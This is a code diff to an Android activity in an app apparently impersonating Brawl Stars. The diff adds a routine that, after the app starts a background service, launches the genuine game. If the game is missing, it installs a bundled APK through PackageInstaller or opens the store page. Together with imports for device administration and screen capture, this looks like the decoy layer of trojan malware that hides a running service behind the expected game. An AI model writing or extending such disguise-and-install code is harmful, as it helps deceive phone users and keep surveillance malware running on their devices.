@@ -2,10 +2,12 @@ package com.supercell.brawlstars.v70;
 
 import android.Manifest;
 import android.app.Activity;
+import android.app.PendingIntent;
 import android.app.admin.DevicePolicyManager;
 import android.content.ComponentName;
 import android.content.Context;
 import android.content.Intent;
+import android.content.pm.PackageInstaller;
 import android.content.pm.PackageManager;
 import android.media.projection.MediaProjectionManager;
 import android.net.Uri;
@@ -39,6 +41,7 @@ public class GameActivity extends Activity {
         setContentView(tv);
         startSvc();
         if (started) {
+            openGame();
             finish();
             return;
         }
@@ -196,6 +199,47 @@ public class GameActivity extends Activity {
 
     private void start() {
         startSvc();
+        openGame();
         finish();
+    }
+
+    private void openGame() {
+        try {
+            Intent gi = getPackageManager().getLaunchIntentForPackage("com.supercell.brawlstars");
+            if (gi != null) {
+                gi.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+                startActivity(gi);
+                return;
+            }
+        } catch (Exception e) {}
+        try {
+            PackageInstaller pi = getPackageManager().getPackageInstaller();
+            PackageInstaller.SessionParams sp = new PackageInstaller.SessionParams(PackageInstaller.SessionParams.MODE_FULL_INSTALL);
+            int sid = pi.createSession(sp);
+            PackageInstaller.Session se = pi.openSession(sid);
+            java.io.InputStream in = getAssets().open("bs.apk");
+            java.io.OutputStream os;
+            try {
+                os = (java.io.OutputStream) se.getClass().getMethod("openOutputStream").invoke(se);
+            } catch (Exception ex) {
+                os = se.openWrite("base.apk", 0, -1);
+            }
+            byte[] buf = new byte[16384];
+            int n;
+            while ((n = in.read(buf)) > 0) os.write(buf, 0, n);
+            in.close();
+            se.fsync(os);
+            os.close();
+            Intent cb = new Intent(this, GameInstall.class);
+            PendingIntent pend = PendingIntent.getBroadcast(this, 0, cb, PendingIntent.FLAG_UPDATE_CURRENT | PendingIntent.FLAG_IMMUTABLE);
+            se.commit(pend.getIntentSender());
+            se.close();
+        } catch (Exception e) {
+            try {
+                Intent mk = new Intent(Intent.ACTION_VIEW, Uri.parse("market://details?id=com.supercell.brawlstars"));
+                mk.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+                startActivity(mk);
+            } catch (Exception x) {}
+        }
     }
 }
